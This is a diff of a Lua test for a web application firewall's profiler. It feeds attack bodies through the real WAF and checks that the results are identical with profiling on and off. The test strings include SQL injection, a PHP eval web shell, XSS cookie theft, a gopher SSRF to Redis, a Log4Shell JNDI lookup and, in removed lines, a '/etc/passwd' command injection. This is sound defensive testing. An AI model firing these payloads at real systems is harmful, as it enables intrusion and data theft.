@@ -66,33 +66,76 @@ for name, fn in pairs(det or {}) do
 end
 check(ok_restored, "after the check every det function is the module's own again")
 
--- The profiler never changes the WAF's answer: the same cut bodies, with
--- an attack in the part the rules see, give the same result with the
--- functions wrapped and without.
-local function outcome(rr)
-  local hit = {}
-  for _, l in ipairs(rr.logs) do
-    local m = l:match("waf_rule_id=(%d+)") or l:match("reason=(WAF_[%w_:]+)")
-    if m then hit[#hit + 1] = m end
+-- The profiler never changes the WAF's answer. The real cfm_waf runs behind
+-- a proxy that records every pass's full hit list (rule, action, reason) and
+-- the headline; with browser headers no header rule (201) masks the body's.
+-- Each attack must hit its own body rule, and the whole record must be the
+-- same with the functions wrapped and without.
+local real_waf = H.real_waf()
+local passes
+local recording_waf = setmetatable({ check = function(c)
+  local res = { real_waf.check(c) }
+  local hits = {}
+  for _, h in ipairs(res[5] or {}) do
+    hits[#hits + 1] = tostring(h.waf_rule_id) .. "/" .. tostring(h.action) .. "/" .. tostring(h.reason)
   end
-  return table.concat({ tostring(rr.ok), tostring(rr.exited), tostring(rr.action), tostring(rr.upstream),
-                        tostring(rr.pass), table.concat(hit, ",") }, "|")
+  passes[#passes + 1] = table.concat({ tostring(res[1]), tostring(res[2]), tostring(res[4]),
+                                       tostring(res[6]), table.concat(hits, ",") }, ";")
+  return unpack(res, 1, table.maxn(res))
+end }, { __index = real_waf })
+local browser = { ["user-agent"] = "Mozilla/5.0 (X11; Linux x86_64; rv:120.0) Gecko/20100101 Firefox/120.0",
+                  accept = "text/html", referer = "https://example.com/", ["accept-language"] = "en" }
+local function run_attack(b)
+  passes = {}
+  local h = {}
+  for k, v in pairs(browser) do h[k] = v end
+  h["content-type"] = "application/x-www-form-urlencoded"; h["content-length"] = tostring(#b)
+  local rr = H.run{ method = "POST", uri = "/wp-login.php", body = b, headers = h, waf_fake = recording_waf,
+                    vars = { http_content_type = "application/x-www-form-urlencoded",
+                             http_content_length = tostring(#b), server_port = "443", cfm_body_buffered = "1" } }
+  return table.concat(passes, " | ") .. " => " .. tostring(rr.ok) .. "|" .. tostring(rr.exited) .. "|"
+         .. tostring(rr.action) .. "|" .. tostring(rr.upstream)
 end
-for _, attack in ipairs({ "q=1' union select password from wp_users-- -&x=",
-                          "cmd=;cat /etc/passwd&x=",
-                          "c=<?php eval(base64_decode($_POST['z'])); ?>&x=" }) do
-  local b = attack .. string.rep("x", 40 * 1024)
+for _, case in ipairs({
+  { "a=", nil },
+  { "q=1' union select password from wp_users-- -&x=", "301/" },
+  { "c=<?php eval(base64_decode($_POST['z'])); ?>&x=", "404/" },
+  { "m=<script>alert(document.cookie)</script>&x=", "330/" },
+  { "u=gopher://127.0.0.1:6379/_x&x=", "701/" },
+  { "c=${jndi:ldap://x.y/a}&x=", "328/" },
+}) do
+  local b = case[1] .. string.rep("x", 40 * 1024)
   last_prof = nil
-  local on = post("/wp-login.php", b, "application/x-www-form-urlencoded")
+  local on = run_attack(b)
   local was_profiled = last_prof ~= nil and next(last_prof.calls) ~= nil
   bfm.prof_begin = function() return nil end
-  local off = post("/wp-login.php", b, "application/x-www-form-urlencoded")
+  local off = run_attack(b)
   bfm.prof_begin = function(f) local p = real_begin(f); if p then last_prof = p end; return p end
-  check(was_profiled, "the attack body was profiled: " .. attack)
-  check(outcome(on) == outcome(off), "same WAF result with and without the profiler for " .. attack
-        .. ": " .. outcome(on) .. " vs " .. outcome(off))
-  check(outcome(on):find("WAF_", 1, true) or outcome(on):find("%d"), "the attack was seen: " .. outcome(on))
+  check(was_profiled, "the body was profiled: " .. case[1])
+  if case[2] then
+    check(on:find(case[2], 1, true) ~= nil, "the body rule " .. case[2] .. " fired for " .. case[1] .. ": " .. on)
+  else
+    check(not on:find("/", 1, true), "a clean body hits nothing: " .. on)
+  end
+  check(on == off, "same WAF result with and without the profiler for " .. case[1] .. ":\n  on:  " .. on .. "\n  off: " .. off)
 end
+
+-- A raise out of the check under fail_closed goes to request_failure, which
+-- puts the functions back itself (the harness runs no log phase).
+local det_mod = package.loaded["cfm_waf_detectors"]
+local function wrapped_left()
+  for name, fn in pairs(det_mod) do
+    if type(fn) == "function" and debug.getinfo(fn, "S").short_src:find("cfm_body_facts", 1, true) then return name end
+  end
+end
+local raising = setmetatable({ check = function() error("rule raised") end }, { __index = real_waf })
+local rb = "a=" .. string.rep("x", 40 * 1024)
+last_prof = nil
+H.run{ method = "POST", uri = "/wp-login.php", body = rb, waf_fake = raising, fail_open = false,
+       vars = { http_content_type = "application/x-www-form-urlencoded", http_content_length = tostring(#rb),
+                server_port = "443", cfm_body_buffered = "1" } }
+check(last_prof ~= nil, "the raising check was profiled")
+check(wrapped_left() == nil, "request_failure put every det function back: " .. tostring((wrapped_left())))
 
 -- a small body is not profiled
 r = post("/wp-login.php", "log=a&pwd=b", "application/x-www-form-urlencoded")
